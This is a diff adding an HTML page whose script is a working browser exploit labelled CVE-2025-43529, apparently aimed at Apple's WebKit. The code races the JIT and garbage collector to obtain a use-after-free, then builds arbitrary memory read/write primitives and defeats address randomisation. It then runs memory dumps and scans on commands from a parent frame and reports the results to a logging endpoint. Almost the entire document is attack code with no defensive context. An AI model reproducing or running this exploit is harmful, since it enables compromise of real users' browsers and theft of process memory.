@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>w</title></head><body>
+<script>
+
+(function(){
+'use strict';
+var head=document.getElementById('head'), env=document.getElementById('env'), logEl=document.getElementById('log');
+var lines=[];
+function say(s){lines.push(s); if(lines.length>60) lines.shift(); logEl.innerHTML='';
+  lines.forEach(function(x){var d=document.createElement('div');
+    d.className=/OK|WIN|★/.test(x)?'ok':/ERR|FAIL|no /.test(x)?'err':'dim';
+    d.textContent=x; logEl.appendChild(d);});}
+function rep(k,v){try{var x=new XMLHttpRequest();
+  x.open('GET','/log.html?id='+encodeURIComponent(k)+'&text='+encodeURIComponent(String(v).slice(0,900)),true);
+  x.send(null);}catch(e){}}
+function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
+
+var UA=navigator.userAgent;
+env.textContent=UA.slice(0,110);
+rep('L-env','LOOP | '+UA.slice(0,90));
+
+/* ---------- 转换 ---------- */
+var _ab=new ArrayBuffer(8), _u64=new BigUint64Array(_ab), _f64=new Float64Array(_ab);
+function itof(v){_u64[0]=BigInt(v);return _f64[0];}
+function ftoi(f){_f64[0]=f;return _u64[0];}
+function B2D(b){_u64[0]=BigInt.asUintN(64,BigInt(b));return _f64[0];}
+function D2B(d){_f64[0]=d;return _u64[0];}
+BigInt.fromDouble=function(d){return D2B(d);};
+BigInt.prototype.asDouble=function(){return B2D(this);};
+BigInt.prototype.add=function(x){return this+BigInt(x);};
+BigInt.prototype.sub=function(x){return this-BigInt(x);};
+BigInt.prototype.asInt32s=function(){
+  var v=BigInt.asUintN(64,this);
+  return [Number((v>>32n)&0xFFFFFFFFn)|0, Number(v&0xFFFFFFFFn)|0];
+};
+function hx(v){return v.toString(16);}
+
+/* ---------- CVE-2025-43529 ---------- */
+var arr=new Array(0x40_0000).fill(1.1);
+var arr_index=arr.length-1;
+var reclaimed=[];
+
+function foo(flag,k,allocCount){
+  var A={p0:0x41414141,p1:1.1,p2:2.2};
+  arr[arr_index]=A;
+  var forGC=[];
+  var a=new Date(1111); a[0]=1.1;
+  for(var j=0;j<allocCount;++j){ forGC.push(new ArrayBuffer(0x80_0000)); }
+  A.p2=forGC;
+  var b={p0:0x42424242,p1:1.1};
+  var f; f=b; if(flag){ f=1.1; }
+  A.p1=f;
+  var v=1.1;
+  for(var i=0;i<1e6;++i){ for(var j2=0;j2<k;++j2){ v=i; v=j2; } }
+  b.p0=v; b.p1=a;
+}
+function recursive(n){ if(n===0) return; n=n|0; recursive(n-1); }
+
+function warmup(){
+  foo(true,1,1); foo(false,1,1);
+  for(var i=0;i<1000;++i) foo(false,0,0);
+  for(var i2=0;i2<10000;i2++) recursive(i2);
+}
+
+function raceOnce(rounds){
+  for(var r=0;r<rounds;r++){
+    foo(false,10,r%5+1);
+    recursive(10000);
+    for(var i=0;i<3;++i) new ArrayBuffer(0x4000);
+    var freed=arr[arr_index].p1.p1;
+    var noCow=13.37, win=false;
+    for(var i3=0;i3<16;++i3){
+      var ra=[13.37,2.2,3.3,4.4,noCow];
+      reclaimed.push(ra);
+      if(freed[0]===13.37){ win=true; break; }
+    }
+    if(reclaimed.length>4000) reclaimed.splice(0,2000);
+    if(win) return freed;
+  }
+  return null;
+}
+
+/* ---------- 建 R/W（已验证） ---------- */
+function buildRW(freed){
+  var boxed_arr=reclaimed[reclaimed.length-1];
+  boxed_arr[0]={};
+  var unboxed_arr=freed;
+  var p_rce={
+    addrof:function(o){ boxed_arr[0]=o; var rv=unboxed_arr[0]; unboxed_arr[0]=13.37; return rv; },
+    fakeobj:function(d){ unboxed_arr[0]=d; var rv=boxed_arr[0]; unboxed_arr[0]=13.37; return rv; }
+  };
+  function addrof(o){ return BigInt.fromDouble(p_rce.addrof(o)); }
+  function fakeobj(a){ return p_rce.fakeobj(a.asDouble()); }
+
+  var junk0=new Array(4).fill(1.1); junk0[0]=1.1; junk0[1]=1.1;
+  var scribble_element=new Array(4).fill(1.1); scribble_element[0]=1.1; scribble_element[1]=1.1;
+  var results=new Array(2).fill(1.1); results[0]=1.1; results[1]=1.1;
+
+  var holder={ p1: fakeobj(0x0108240700006000n), p2: scribble_element };
+  var scribble=fakeobj(addrof(holder)+0x10n);
+  for(var i=0;i<2;i++){ var aa=(i===0)?scribble:junk0; results[i]=aa[0]; }
+  holder.p1=results[0];
+  scribble_element.p3=1.1;
+  scribble_element[0]=1.1;
+  var dacell=BigInt.fromDouble(scribble[0]);
+  holder.p1=fakeobj(dacell);
+  var original_cell=scribble[0];
+
+  var rb=new BigUint64Array(4);
+  scribble[1]=addrof(rb).add(8n).asDouble();
+  var rbf=BigInt.fromDouble(scribble_element[1]);
+  rb[0]=0x10000000006n;
+  rb[1]=rbf.add(0x10n);
+  var rstr='\u4444'.repeat(0x10);
+  [][rstr];
+  scribble[1]=addrof(rstr).add(8n).asDouble();
+  scribble_element[0]=rbf.asDouble();
+
+  var SAFE_MV=rbf.add(0x10n);
+  function read64(addr){
+    rb[1]=addr;
+    var a0=BigInt(rstr.charCodeAt(0));
+    var a1=BigInt(rstr.charCodeAt(1))<<16n;
+    var a2=BigInt(rstr.charCodeAt(2))<<32n;
+    var a3=BigInt(rstr.charCodeAt(3))<<48n;
+    rb[1]=SAFE_MV;
+    return a0|a1|a2|a3;
+  }
+  function write64(addr,value){
+    scribble[0]=original_cell;
+    scribble[1]=(addr+0x10n).asDouble();
+    if(value===0n){ scribble_element.p3=1; delete scribble_element.p3; }
+    else if(value<0x2000000000000n){ scribble_element.p3=fakeobj(value); }
+    else if(value<=0x7ff2000000000000n || (value>=0x8002000000000000n && value<=0xfff0000000000000n)){
+      scribble_element.p3=value.sub(0x2000000000000n).asDouble();
+    } else {
+      var oa=addr.add(8n), ov=read64(oa);
+      var hl=value.asInt32s();
+      scribble_element.p3=hl[0];
+      scribble[1]=(addr+0x14n).asDouble();
+      scribble_element.p3=hl[1];
+      write64(oa,ov);
+    }
+  }
+
+  /* 自检 */
+  var canary=[1.1,2.2,3.3];
+  var ca=addrof(canary);
+  var cbf=read64(ca+8n);
+  var e0=read64(cbf);
+  var ok=(e0===0x3ff199999999999an);
+  if(!ok) return null;
+
+  /* slide */
+  var SLIDE=0n, JBASE=0n;
+  try{
+    var ex=read64(addrof(parseFloat)+0x18n);
+    var gfpf=read64(ex+0x28n) & 0x7fffffffffn;
+    SLIDE=gfpf-0x19f2eaefcn;
+    var b=gfpf & ~0xfffn;
+    for(var i=0;i<0x30000;i++){
+      var w=0n; try{ w=read64(b); }catch(e){ break; }
+      if((w & 0xffffffffn)===0xfeedfacfn){ JBASE=b; break; }
+      b=b-0x1000n;
+    }
+  }catch(e){}
+
+  return { read64:read64, write64:write64, addrof:addrof, fakeobj:fakeobj,
+           SLIDE:SLIDE, JBASE:JBASE };
+}
+
+/* ---------- 建立 WebGL2 上下文（触发 RemoteGraphicsContextGLProxy 分配） ---------- */
+var GLPROBE = null;
+try {
+  var _c = document.createElement('canvas');
+  _c.width = 8; _c.height = 8;
+  GLPROBE = _c.getContext('webgl2', { antialias: false, preserveDrawingBuffer: true });
+  if (GLPROBE) {
+    var _dbg = GLPROBE.getExtension('WEBGL_debug_renderer_info');
+    var _r = _dbg ? GLPROBE.getParameter(_dbg.UNMASKED_RENDERER_WEBGL) : 'n/a';
+    rep('L-gl', 'webgl2 ok renderer=' + String(_r).slice(0, 60));
+    /* 真实绘制一次，确保 GPU 进程侧对象建好 */
+    GLPROBE.clearColor(0.1, 0.2, 0.3, 1.0);
+    GLPROBE.clear(GLPROBE.COLOR_BUFFER_BIT);
+    GLPROBE.finish();
+  } else {
+    rep('L-gl', 'webgl2 null');
+  }
+} catch (e) { rep('L-gl', 'throw ' + e.message); }
+
+/* ---------- 任务执行 ---------- */
+async function runTask(task, rw){
+  var read64=rw.read64, SLIDE=rw.SLIDE;
+
+  if(task.type==='gapis'){
+    if(SLIDE<=0n){ rep('L-gapis','no slide'); return; }
+    var GAPIS=0x18eb09e08n+SLIDE;
+    var APIs=0n; try{ APIs=read64(GAPIS); }catch(e){}
+    rep('L-GAPIS','gapis=0x'+hx(GAPIS)+' apis=0x'+hx(APIs));
+    if(APIs>0x1000n && APIs<0x400000000n){
+      var VT=0n; try{ VT=read64(APIs)&0x7fffffffffn; }catch(e){}
+      rep('L-VT','apis=0x'+hx(APIs)+' vt=0x'+hx(VT));
+      if(VT>0x1000n && VT<0x400000000n){
+        var a=[],b=[],c=[],d=[];
+        try{a[0]=read64(VT);}catch(e){}
+        try{b[0]=read64(VT+8n);}catch(e){}
+        try{c[0]=read64(VT+0x10n);}catch(e){}
+        try{d[0]=read64(VT+0x18n);}catch(e){}
+        rep('L-VT0','0=0x'+hx(a[0])+' 8=0x'+hx(b[0])+' 10=0x'+hx(c[0])+' 18=0x'+hx(d[0]));
+      }
+      var lk=0n,sz=0n;
+      try{ lk=read64(APIs+0x70n); }catch(e){}
+      try{ sz=read64(APIs+0xc0n); }catch(e){}
+      rep('L-OFF','lock=0x'+hx(lk)+' buf=0x'+hx(APIs+0xb8n)+' sz=0x'+hx(sz));
+    }
+    return;
+  }
+
+  if(task.type==='readv'){
+    /* addr 是 dyld shared cache 内的静态 vaddr，页面自己加 slide */
+    var base=BigInt(task.addr||'0') + SLIDE;
+    var n=Math.min(task.len||8, 16);
+    var out=[];
+    for(var i=0;i<n;i++){
+      var v=0n; try{ v=read64(base+BigInt(i*8)); }catch(e){ out.push('E'); break; }
+      out.push(hx(v));
+    }
+    rep('L-readv','vaddr=0x'+hx(BigInt(task.addr||'0'))+' rt=0x'+hx(base)+' :: '+out.join(' '));
+    return;
+  }
+
+  if(task.type==='read'){
+    /* task.addr / task.len : dump memory */
+    var base=BigInt(task.addr||'0');
+    var n=Math.min(task.len||8, 16);
+    var out=[];
+    for(var i=0;i<n;i++){
+      var v=0n; try{ v=read64(base+BigInt(i*8)); }catch(e){ out.push('E'); break; }
+      out.push(hx(v));
+    }
+    rep('L-read','addr=0x'+hx(base)+' :: '+out.join(' '));
+    return;
+  }
+
+  if(task.type==='scan'){
+    /* 分段扫描：[start, start+bytes)，每段 4KB 先探页首再逐 8 字节读。
+       probe=1 时只探页首，报告哪些页可读，不进入扫描。 */
+    var start=BigInt(task.start||'0');
+    var total=Math.min(Number(task.bytes||0x10000), 0x400000);
+    var mode=task.mode||'nopac';
+    var targets=(task.targets||[]).map(function(s){return BigInt(s);});
+    var targetNoPac=targets.map(function(v){return v & 0x7fffffffffn;});
+    var probeOnly = !!task.probe;
+    var found=[], readable=[], dead=[];
+    var pages=Math.floor(total/0x1000);
+
+    for (var pi=0; pi<pages; pi++){
+      var pageStart = start + BigInt(pi*0x1000);
+      var probeVal=0n, ok=false;
+      try { probeVal = read64(pageStart); ok=true; } catch(e){ ok=false; }
+      if (!ok){ dead.push(hx(pageStart)); continue; }
+      readable.push(hx(pageStart));
+      if (probeOnly) continue;
+      var n = 0x1000/8;
+      for (var i=0;i<n;i++){
+        var a = pageStart + BigInt(i*8);
+        var v=0n;
+        try{ v=read64(a); }catch(e){ break; }
+        var hit=false;
+        for (var k=0;k<targets.length;k++){
+          if (mode==='exact' ? (v===targets[k]) : ((v & 0x7fffffffffn)===targetNoPac[k])) { hit=true; break; }
+        }
+        if (hit){ found.push(hx(a)+':0x'+hx(v)); if(found.length>=8) break; }
+      }
+      if (found.length>=8) break;
+    }
+
+    if (probeOnly){
+      rep('L-probe','pages='+pages+' readable='+readable.length+' dead='+dead.length+
+          ' :: R['+readable.slice(0,12).join(',')+'] D['+dead.slice(0,12).join(',')+']');
+      return;
+    }
+    rep('L-scan','start=0x'+hx(start)+' pages='+pages+' readable='+readable.length+
+        ' dead='+dead.length+' hits='+found.length+' :: '+found.join(' '));
+    return;
+  }
+
+  if(task.type==='find'){
+    /* task.pattern (hex uint32 LE) near task.start, scan task.pages pages */
+    var start=BigInt(task.start||'0');
+    var pages=Math.min(task.pages||64, 512);
+    var pat=BigInt(task.pattern||'0');
+    var found=[];
+    for(var p=0;p<pages;p++){
+      var a=start+BigInt(p*0x1000);
+      var w=0n; try{ w=read64(a); }catch(e){ break; }
+      if(w===pat) found.push(hx(a));
+      if(found.length>=4) break;
+    }
+    rep('L-find','n='+found.length+' :: '+found.join(' '));
+    return;
+  }
+
+  rep('L-task','unknown type '+task.type);
+}
+
+
+/* ---------- worker: run one task from parent ---------- */
+function wlog(s){ try{ parent.postMessage({kind:'log', text:String(s)}, '*'); }catch(e){} }
+
+async function doTask(task){
+  var freed=null;
+  for(var at=0; at<8 && !freed; at++){
+    wlog('race '+(at+1));
+    try{ warmup(); }catch(e){}
+    freed=raceOnce(400);
+    if(!freed) await sleep(220);
+  }
+  if(!freed){ parent.postMessage({kind:'fail', reason:'nouaf'}, '*'); return; }
+  wlog('uaf ok');
+  var rw=null;
+  try{ rw=buildRW(freed); }catch(e){ wlog('buildRW threw '+e.message); }
+  if(!rw){ parent.postMessage({kind:'fail', reason:'norw'}, '*'); return; }
+  wlog('rw ok slide=0x'+hx(rw.SLIDE));
+  parent.postMessage({kind:'ready', slide: hx(rw.SLIDE)}, '*');
+  try{ await runTask(task, rw); }catch(e){ wlog('runTask threw '+e.message); }
+  parent.postMessage({kind:'done'}, '*');
+}
+
+window.addEventListener('message', function(ev){
+  var d = ev.data || {};
+  if (d.kind === 'task'){ doTask(d.task); }
+});
+parent.postMessage({kind:'loaded'}, '*');
+
+})();
+</script>
+</body></html>
